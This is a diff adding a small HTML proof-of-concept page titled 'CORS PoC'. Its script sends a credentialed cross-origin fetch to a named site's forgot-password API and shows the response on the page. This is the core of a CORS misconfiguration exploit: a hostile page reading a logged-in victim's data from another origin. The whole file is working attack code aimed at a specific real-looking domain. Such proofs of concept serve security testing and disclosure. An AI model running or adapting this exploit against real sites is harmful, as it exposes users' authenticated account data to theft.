@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<body>
+  <h2>CORS PoC</h2>
+  <button onclick="corsExploit()">Test CORS</button>
+  <pre id="output"></pre>
+
+  <script>
+    function corsExploit() {
+      fetch("https://jobs.af/api/v2.6/users/forgot-password", {
+        credentials: "include"
+      })
+      .then(res => res.text())
+      .then(data => {
+        document.getElementById("output").innerText = data;
+      })
+      .catch(err => console.error(err));
+    }
+  </script>
+</body>
+</html>
